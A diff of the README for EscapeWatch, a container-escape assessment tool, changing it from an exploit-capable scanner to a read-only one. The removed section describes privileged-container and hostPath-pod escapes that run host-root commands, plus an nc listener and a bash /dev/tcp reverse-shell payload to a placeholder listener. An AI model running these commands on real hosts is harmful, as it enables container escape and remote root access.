@@ -1,39 +1,74 @@
 # EscapeWatch
 
-**Defensive container escape risk assessment framework**
+**Defensive container-to-host isolation assessment**
 
-EscapeWatch is a security assessment tool that detects container escape paths, dangerous runtime configurations, and hardening gaps in Docker, Kubernetes and containerd environments. It produces reports with actionable remediation guidance.
+EscapeWatch is a **read-only** security assessment tool. Run inside a container
+or Kubernetes pod, it reports the observable evidence about how well the current
+workload is isolated from its underlying host or worker node — capabilities,
+namespaces, mounts, devices, runtime interfaces, Kubernetes identity, and
+kernel/runtime advisory exposure — with remediation guidance.
 
-> **Execution modes:** The default local scan performs passive filesystem and kernel-state inspection. `--active` allows non-mutating network and Kubernetes API probes, which can create server audit logs. `--verify exploit --allow-mutating-exploits` runs disposable exploit proofs and may create/delete runtime or cluster resources plus a temporary marker under the node's `/tmp`.
+It answers *which isolation controls are present, which are weakened, and where
+the evidence is incomplete.* It is **not** an exploit framework: it never
+mutates host, runtime, or cluster state, and it never proves an escape by
+performing one.
+
+> **Execution modes.** The default scan is **local-only** and makes no network
+> calls — it reads current-process and container metadata. `--active` adds
+> **bounded, read-only** network/API reads: cloud-metadata endpoint reachability
+> and in-cluster Kubernetes `GET`/`LIST` reads plus non-persistent
+> `SelfSubjectAccessReview` authorization reviews. Nothing EscapeWatch does
+> mutates state. See [docs/safety-contract.md](docs/safety-contract.md).
 
 ## Features
 
-- **Environment Detection** — Automatically identifies Docker containers, Kubernetes pods, containerd workloads, and host systems
-- **47 Security Checks** across 10 categories:
-  - Runtime privileges (capabilities, seccomp, AppArmor, SELinux)
-  - Filesystem and mounts (runtime sockets, host paths, writable cgroups)
+- **Environment detection** — identifies Docker containers, Kubernetes pods,
+  containerd workloads, and host systems.
+- **45 read-only checks / 62 finding identifiers** across 10 categories:
+  - Runtime privileges (capabilities, ambient capabilities, seccomp, AppArmor, SELinux)
+  - Filesystem and mounts (runtime sockets, host paths, writable cgroups, devices)
   - Namespace isolation (hostPID, hostNetwork, hostIPC, UTS, user namespaces)
-  - Kubernetes (service account tokens, RBAC, API reachability, admission webhooks)
-  - Cloud metadata endpoint exposure and IMDSv1/v2 detection
-  - Secrets in environment variables and process environments
-  - Runtime socket and dangerous port discovery
-  - **Runtime version fingerprinting** — runc, containerd, CRI-O, BuildKit CVEs (EW-RT-*)
-  - **Kernel vulnerability detection** — DirtyPipe, GameOver(lay), io_uring UAF, eBPF (EW-KERN-*)
-  - **Attack chain detection** — composite multi-condition escape paths (EW-CHAIN-*)
-- **Risk Scoring** — Weighted severity/confidence scoring with letter grades (A–F)
-- **Multiple Output Formats** — Rich terminal, compact, JSON, SARIF v2.1.0
-- **CI/CD Integration** — Non-interactive mode with configurable failure thresholds
-- **Plugin Architecture** — Easily add custom checks
+  - Kubernetes (service-account tokens, effective RBAC via authorization review, API reachability, admission webhooks)
+  - Cloud metadata endpoint exposure and IMDSv1/v2 posture
+  - Secrets in environment variables and mounted files (redacted)
+  - Runtime socket and dangerous-port discovery (metadata only)
+  - Runtime version fingerprinting — runc, containerd, CRI-O, BuildKit advisories (`EW-RT-*`)
+  - Kernel advisory exposure — DirtyPipe, GameOver(lay), io_uring, unprivileged eBPF (`EW-KERN-*`)
+  - Attack-chain correlation — composite multi-condition observations (`EW-CHAIN-*`)
+- **Built-in advisory catalog** — the runtime- and kernel-advisory checks cite a
+  single central CVE catalog (component, affected/fixed versions, severity, and
+  reference URLs) rather than scattering the data across checks. List it with
+  `escapewatch --advisories` (text, or `--format json`). See
+  [docs/advisories.md](docs/advisories.md).
+- **Evidence model** — every finding carries a read-only **state**
+  (`control-present`, `control-weakness`, `potential-exposure`, `inconclusive`,
+  `not-applicable`), with **severity** (consequence) and **confidence**
+  (evidence quality) kept separate. See [docs/evidence-model.md](docs/evidence-model.md).
+- **Risk scoring** — weighted severity × confidence with letter grades (A–F, and
+  **U** for an incomplete assessment).
+- **Multiple output formats** — rich terminal, compact, JSON, SARIF v2.1.0.
+- **CI/CD integration** — non-interactive mode with a configurable failure threshold.
+- **Plugin architecture** — register custom checks via the check registry.
 
-## Quick Start
+## Quick start
+
+### Build
+
+EscapeWatch builds to a single static, dependency-free binary (CGO disabled),
+cross-compilable for `linux/amd64` and `linux/arm64`:
+
+```bash
+# Build dist/escapewatch
+make go-build
+
+# Or run directly from source
+go run ./cmd/escapewatch
+```
 
 ### Run
 
 ```bash
-# From a checkout
-pip install .
-
-# Full terminal report
+# Full terminal report (local-only, no network)
 escapewatch
 
 # JSON output
@@ -51,147 +86,112 @@ escapewatch --format compact
 # Filter to specific categories
 escapewatch -c runtime-privileges -c filesystem-mounts
 
-# Confirm candidates with non-mutating operational probes
-escapewatch --verify safe --confirmed-only
+# List the built-in CVE/advisory catalog (text or JSON)
+escapewatch --advisories
+escapewatch --advisories --format json
 
-# End-to-end host-write proof for Docker API or Kubernetes pod-create paths.
-# The image must already exist in the runtime/registry and provide /bin/sh.
-escapewatch --verify exploit --confirmed-only \
-  --allow-mutating-exploits --exploit-image busybox:1.36
-
-# Run only the proof associated with one finding
-escapewatch --verify exploit --verify-id EW-FS-001 --confirmed-only \
-  --allow-mutating-exploits --exploit-image busybox:1.36
+# Add bounded, read-only network/API reads (cloud reachability + Kubernetes reads
+# and non-persistent authorization reviews). Never mutates state.
+escapewatch --active
 ```
 
-### Run Inside a Container
+### Run inside a container
+
+If you are already inside the container, download a released binary straight from
+GitHub and run it — it is statically linked, so no runtime or interpreter is
+required:
 
 ```bash
-# Copy the standalone binary built with `make build-binary`
+# Choose a release version and detect the architecture
+VERSION=0.4.0
+case "$(uname -m)" in
+  x86_64)        ARCH=amd64 ;;
+  aarch64|arm64) ARCH=arm64 ;;
+  *) echo "unsupported arch: $(uname -m)" >&2; exit 1 ;;
+esac
+
+# Download, extract just the binary from the archive, and run
+curl -fsSL "https://github.com/litemars/EscapeWatch/releases/download/v${VERSION}/escapewatch_${VERSION}_linux_${ARCH}.tar.gz" \
+  | tar -xzf - escapewatch
+./escapewatch --format json
+```
+
+To grab the newest version automatically, resolve the latest tag first:
+
+```bash
+VERSION=$(curl -fsSL https://api.github.com/repos/litemars/EscapeWatch/releases/latest \
+  | grep '"tag_name":' | cut -d'"' -f4 | sed 's/^v//')
+```
+
+> **Verify before running.** EscapeWatch is a security tool — prefer the signed
+> download flow (cosign signature over the checksum manifest) in
+> [docs/releasing.md](docs/releasing.md) over piping an unverified binary. On a
+> minimal image without `curl`, substitute `wget -qO-`.
+
+Alternatively, copy a locally built binary in from the host:
+
+```bash
+# Built with `make go-build`
 docker cp dist/escapewatch mycontainer:/usr/local/bin/
 docker exec mycontainer escapewatch --format json
 ```
 
-Copying a normal `pip` console-script launcher without its Python package and
-dependencies is not sufficient.
+### Releases
 
-## Exploitability Validation
+Tagged releases publish reproducible, statically linked `linux/amd64` and
+`linux/arm64` binaries with SHA-256 checksums, a per-archive SBOM, a keyless
+[cosign](https://docs.sigstore.dev/) signature over the checksum manifest, and
+SLSA build-provenance attestations. See [docs/releasing.md](docs/releasing.md)
+for how releases are cut and how to verify a download.
 
-Every result includes a `verification` object with one of these states:
+## Evidence model
 
-- `confirmed`: the exact API operation or boundary primitive worked
-- `rejected`: a required syscall, permission, admission decision, or connection blocked it
-- `unknown`: the candidate remains unresolved, for example because a distribution may have backported a kernel fix
-- `unsupported`: the observation is a hardening prerequisite, not a standalone exploit
-- `not-run`: validation was not requested
+EscapeWatch reports what the observable evidence supports — it does not prove an
+escape by performing one. Each finding has three independent attributes:
 
-Safe validation includes authenticated Docker API requests, exact Kubernetes
-`SelfSubjectAccessReview` and admission dry-runs, runtime/abstract-socket
-connections, `O_WRONLY` kernel-interface checks, `process_vm_readv`, AWS IAM
-credential retrieval without returning credential values, and harmless
-`BPF_MAP_CREATE` / `io_uring_setup` syscall probes.
+- **State** — the read-only verdict:
+  - `control-present` — the assessed isolation control is configured/enforced.
+  - `control-weakness` — directly observed configuration weakens a control.
+  - `potential-exposure` — evidence suggests risk but does not establish a
+    reachable condition (for example a version within an advisory range whose
+    backport status is unknown).
+  - `inconclusive` — evidence is unavailable, contradictory, or insufficient.
+  - `not-applicable` — the check does not apply to the detected environment.
+- **Severity** — the consequence *if* the weakness is relevant in context
+  (`critical`/`high`/`medium`/`low`/`info`).
+- **Confidence** — the quality of the evidence (`high`/`medium`/`low`).
 
-Exploit mode currently adds two full disposable host-write proofs:
+A version match or an allowed permission is **never** promoted to a verified
+escape: it stays a `potential-exposure`. A high-confidence observation of a
+*secure* control is `control-present`, not a vulnerability.
 
-- Docker Engine API access: creates a privileged container, confirms its UID 0 maps to initial-host UID 0, bind-mounts the node root, verifies a random node `/tmp` marker, removes the marker, and deletes the container.
-- Kubernetes pod-create access: creates a privileged `hostPath: /` Pod, confirms its UID 0 maps to initial-host UID 0, verifies a random node `/tmp` marker through Pod logs, removes the marker, and deletes the Pod.
+See [docs/evidence-model.md](docs/evidence-model.md) for the full finding
+contract and [docs/safety-contract.md](docs/safety-contract.md) for the
+read-only behavior guarantees. The machine-readable output is versioned by
+`schema_version`; see [schemas/report.schema.json](schemas/report.schema.json).
 
-Version-only kernel/runtime CVEs are deliberately not labeled confirmed. A
-generic CVE payload cannot reliably account for architecture, vendor backports,
-kernel configuration, or the external runtime operation needed to trigger it.
-Their exact prerequisites are retained in the report until an applicable
-end-to-end verifier is available.
+## What EscapeWatch does not do
 
-See [docs/verification.md](docs/verification.md) for the per-finding coverage matrix.
+By design, and enforced by the [safety contract](docs/safety-contract.md),
+EscapeWatch never:
 
-## Host-Root Command and Shell
+- runs exploit code, escape payloads, or exploit chains;
+- executes host commands, opens reverse shells, or starts interactive sessions;
+- acquires or exfiltrates credentials, tokens, or kubeconfigs;
+- connects to runtime sockets to issue control requests;
+- creates, mutates, deletes, or `dryRun`-creates Kubernetes resources, or
+  invokes pod subresources (exec/attach/proxy/portforward/ephemeralcontainers/bind/evict);
+- runs kernel syscall probes or exploit primitives, loads code, or changes sysctls.
 
-EscapeWatch can execute an arbitrary host command only after the Docker or
-Kubernetes host-root proof succeeds. The payload runs as host UID 0 through
-the node root mounted at `/host`. Its output is included in the finding's
-`verification.detail`.
+Introducing any of these requires a new product decision, not an implementation
+detail of a check.
 
-### Docker socket to host-root command
-
-Run inside the container that reported `EW-FS-001`:
-
-```bash
-escapewatch \
-  --category filesystem-mounts \
-  --verify exploit \
-  --verify-id EW-FS-001 \
-  --allow-mutating-exploits \
-  --exploit-image alpine:3.20 \
-  --payload-command 'id; whoami; uname -a' \
-  --verify-timeout 120 \
-  --format json
-```
-
-The image must already be present in the Docker daemon's image store and must
-provide `/bin/sh`. If the socket was discovered at a nonstandard path under
-`/run` or `/tmp`, use `--category runtime-sockets --verify-id EW-SOCK-001`.
-
-### Kubernetes pod-create to host-root command
-
-Run inside the pod that reported `EW-K8S-005-PODS-CREATE`:
-
-```bash
-escapewatch \
-  --category kubernetes \
-  --verify exploit \
-  --verify-id EW-K8S-005-PODS-CREATE \
-  --allow-mutating-exploits \
-  --exploit-image alpine:3.20 \
-  --payload-command 'id; whoami; uname -a' \
-  --verify-timeout 180 \
-  --format json
-```
-
-EscapeWatch first confirms pod deletion authorization, then creates a
-privileged `hostPID`, `hostNetwork`, `hostPath: /` Pod. The payload executes on
-the node chosen by the scheduler. Pod Security Admission, resource quota,
-image policy, or scheduling failure produces `rejected` rather than a shell.
-
-### Interactive reverse root shell
-
-Start a listener on the system receiving the shell:
-
-```bash
-nc -lvnp 4444
-```
-
-Then use the same Docker or Kubernetes command with a reachable listener IP:
-
-```bash
---payload-command '/bin/bash -c "bash -i >& /dev/tcp/LISTENER_IP/4444 0>&1"' \
---verify-timeout 3600
-```
-
-The target node must have `/bin/bash` with `/dev/tcp` support and allow the
-outbound connection. EscapeWatch remains running while the session is open.
-When the shell exits, it verifies the payload exit status and cleans up its
-marker and disposable container or Pod. A proxy that permits Docker `/_ping`
-but blocks container creation will remain `unknown` or `rejected`.
-
-### What does not directly produce a root shell
-
-- `EW-KERN-001` runs the real Dirty Pipe page-cache primitive against a disposable file, but deliberately does not overwrite a host SUID binary.
-- `EW-CHAIN-001` writes the original byte back to host PID 1, proving process-memory write without replacing code.
-- `EW-FS-010` proves host-root SUID planting, but execution still requires a host process to run the file.
-- Seccomp, AppArmor, SELinux, root, capability, and `no_new_privs` findings are prerequisites, not exploits by themselves.
-- runc, BuildKit, CRI-O, and io_uring CVE results remain `unknown` unless an architecture- and lifecycle-specific verifier is available.
-
-Run without `--confirmed-only` initially so a rejected proof's reason remains
-visible. Add `--confirmed-only` when automating only successful boundary
-crossings. Exploit resources use random names and cleanup is attempted; if the
-process or API connection is interrupted, inspect the named resource and node
-`/tmp/.escapewatch-*` before rerunning.
-
-## Output Formats
+## Output formats
 
 ### Terminal (default)
 
-Colored output with severity-coded findings, category breakdowns and remediation guidance.
+Colored output with state- and severity-coded findings, category breakdowns, and
+remediation guidance.
 
 ### JSON
 
@@ -199,59 +199,65 @@ Structured output suitable for programmatic consumption:
 
 ```json
 {
-  "version": "0.2.0",
+  "version": "0.3.0",
+  "schema_version": "1.0.0",
   "environment": { ... },
   "summary": {
-    "total_score": 109.1,
+    "total_score": 124.0,
     "grade": "F",
-    "finding_count": 6
+    "finding_count": 7,
+    "finding_states": { "control-weakness": 5, "potential-exposure": 1, "control-present": 1 }
   },
-  "findings": [ ... ]
+  "findings": [ ... ],
+  "check_errors": [ ... ]
 }
 ```
 
 ### SARIF v2.1.0
 
-Standard static analysis format for integration with GitHub Code Scanning, Azure DevOps, and other CI/CD platforms.
+Standard static-analysis format for GitHub Code Scanning, Azure DevOps, and
+other CI/CD platforms.
 
-### CI Mode
+### CI mode
 
 ```bash
 escapewatch --ci --fail-on medium --format json --output report.json
 ```
 
 Exit codes:
-- `0` — No findings at or above the threshold
-- `1` — Findings at or above the threshold detected
-- `2` — Assessment incomplete or unsupported; no safe pass verdict
+- `0` — no findings at or above the threshold.
+- `1` — findings at or above the threshold detected.
+- `2` — assessment incomplete or unsupported (one or more checks could not read
+  their evidence); no safe pass verdict. An incomplete assessment is graded `U`,
+  so missing visibility can never become a passing result.
 
-CI mode uses safe validation and confirmed findings by default. Pass
-`--include-candidates` to include posture-only candidates; add `--active` when
-you also want non-mutating network/API candidates.
+## Check categories
 
-## Check Categories
-
-| Category | ID Prefix | Description |
+| Category | ID prefix | Description |
 |---|---|---|
 | Runtime Privileges | `EW-PRIV-*` | Capabilities, seccomp, AppArmor, SELinux, root user |
-| Filesystem & Mounts | `EW-FS-*` | Docker sockets, host mounts, writable cgroups, devices |
-| Namespaces | `EW-NS-*` | hostPID, hostNetwork, hostIPC, UTS, user namespace remapping |
-| Kubernetes | `EW-K8S-*` | Service account tokens, RBAC, API access, admission webhooks |
-| Cloud & Metadata | `EW-CLOUD-*` | Cloud metadata reachability, IMDSv1/v2 detection |
-| Secrets Exposure | `EW-SECRET-*` | Environment variables, mounted secrets, /proc/environ |
-| Runtime Sockets | `EW-SOCK-*` | UNIX sockets, abstract sockets, dangerous management ports |
-| Runtime Versions | `EW-RT-*` | runc, containerd, CRI-O, BuildKit CVE fingerprinting |
-| Kernel Vulnerabilities | `EW-KERN-*` | DirtyPipe, GameOver(lay), io_uring UAF, unprivileged eBPF |
-| Attack Chains | `EW-CHAIN-*` | Multi-condition composite escape path detection |
+| Filesystem & Mounts | `EW-FS-*` | Runtime sockets, host mounts, writable cgroups, devices |
+| Namespaces | `EW-NS-*` | hostPID, hostNetwork, hostIPC, UTS, user-namespace remapping |
+| Kubernetes | `EW-K8S-*` | Service-account tokens, effective RBAC, API reachability, admission webhooks |
+| Cloud & Metadata | `EW-CLOUD-*` | Cloud metadata reachability, IMDSv1/v2 posture |
+| Secrets Exposure | `EW-SECRET-*` | Environment variables, mounted secrets, `/proc/*/environ` (redacted) |
+| Runtime Sockets | `EW-SOCK-*` | UNIX sockets, abstract sockets, dangerous management ports (metadata) |
+| Runtime Versions | `EW-RT-*` | runc, containerd, CRI-O, BuildKit advisory fingerprinting |
+| Kernel Advisories | `EW-KERN-*` | DirtyPipe, GameOver(lay), io_uring, unprivileged eBPF |
+| Attack Chains | `EW-CHAIN-*` | Multi-condition composite observations |
 
-See [docs/checks.md](docs/checks.md) for detailed check descriptions.
+See [docs/checks.md](docs/checks.md) for detailed descriptions and
+[docs/check-inventory.md](docs/check-inventory.md) for the generated baseline
+catalog. The CVE references cited by the `EW-RT-*` and `EW-KERN-*` checks come
+from a single built-in advisory catalog — list it with `escapewatch
+--advisories` and see [docs/advisories.md](docs/advisories.md).
 
-## Risk Scoring
+## Risk scoring
 
 Each finding has:
 - **Severity** — CRITICAL (40), HIGH (20), MEDIUM (10), LOW (3), INFO (0)
-- **Confidence** — HIGH (1.0x), MEDIUM (0.7x), LOW (0.4x)
-- **Weighted Score** = severity weight × confidence multiplier
+- **Confidence** — HIGH (1.0×), MEDIUM (0.7×), LOW (0.4×)
+- **Weighted score** = severity weight × confidence multiplier
 
 Overall grade:
 | Score | Grade |
@@ -262,3 +268,13 @@ Overall grade:
 | 50–99 | D |
 | 100+ | F |
 | Incomplete / unsupported assessment | U |
+
+## Project docs
+
+- [docs/safety-contract.md](docs/safety-contract.md) — read-only behavior guarantees.
+- [docs/evidence-model.md](docs/evidence-model.md) — finding states and the finding contract.
+- [docs/check-inventory.md](docs/check-inventory.md) — generated baseline check catalog.
+- [docs/checks.md](docs/checks.md) — per-check reference.
+- [docs/advisories.md](docs/advisories.md) — the built-in CVE/advisory catalog.
+- [docs/releasing.md](docs/releasing.md) — how releases are built, signed, and verified.
+- [schemas/report.schema.json](schemas/report.schema.json) — versioned output schema.
